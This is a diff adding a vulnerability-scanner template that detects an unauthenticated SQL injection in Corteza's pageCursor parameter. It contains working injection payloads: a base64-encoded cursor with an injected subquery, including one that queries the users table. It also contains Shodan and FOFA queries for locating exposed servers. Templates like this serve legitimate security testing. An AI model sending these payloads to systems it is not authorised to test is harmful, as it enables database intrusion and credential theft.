@@ -1,0 +1,62 @@
+id: corteza-pagecursor-sqli
+
+info:
+  name: Corteza < 2026.9.1 - Unauthenticated SQL Injection
+  author: V35HR4J
+  severity: high
+  description: |
+    Corteza before 2026.9.1 is vulnerable to unauthenticated SQL injection via the pageCursor parameter. The base64 JSON cursor's K array names the columns used in the keyset WHERE clause, and keys not present in the sortable column list are interpolated into the query unchanged. Since the sort parameter only validates the cursor prefix, extra keys bypass the whitelist and allow arbitrary subqueries.
+  impact: |
+    Unauthenticated attackers can read the entire database, including users, credentials, compose records and namespaces, using error-based, boolean-based or time-based techniques.
+  remediation: |
+    Upgrade Corteza to version 2026.9.1 or later.
+  reference:
+    - https://github.com/cortezaproject/corteza/security/advisories/GHSA-8j8r-v4vw-x43q
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+    cwe-id: CWE-89
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: cortezaproject
+    product: corteza
+    shodan-query: html:"Corteza doesn't work properly without JavaScript enabled"
+    fofa-query: body="Corteza doesn't work properly without JavaScript enabled"
+  tags: corteza,sqlim,unauth,vuln
+
+variables:
+  probe: "{{rand_text_alpha(12)}}"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        GET /api/system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCAxKSJdLCJLSyI6W1tdLFtdXSwiViI6WzAsMF0sIk0iOlsiIiwiIl0sIkQiOltmYWxzZSxmYWxzZV0sIlIiOmZhbHNlLCJMVCI6ZmFsc2V9 HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(body, "\"response\"")'
+          - '!contains(body, "\"error\"")'
+          - 'contains(content_type, "json")'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        GET /api/system/reminder/?sort=id&pageCursor={{base64("{\"K\":[\"id\",\"(SELECT "+probe+" FROM users)\"],\"KK\":[[],[]],\"V\":[0,0],\"M\":[\"\",\"\"],\"D\":[false,false],\"R\":false,\"LT\":false}")}} HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(to_lower(body), to_lower(probe))'
+          - 'contains(content_type, "json")'
+        condition: and
+# digest: 490a004630440220425b1a2212c5af4ee6245b31ea69c0b0480a579c33be61e7310ac8ee3907eeb302202430b4009755ef2ca0181f79a19ef29cee240787e18a21a1498eb25b06dce45b:922c64590222798bb761d5b6d8e72950
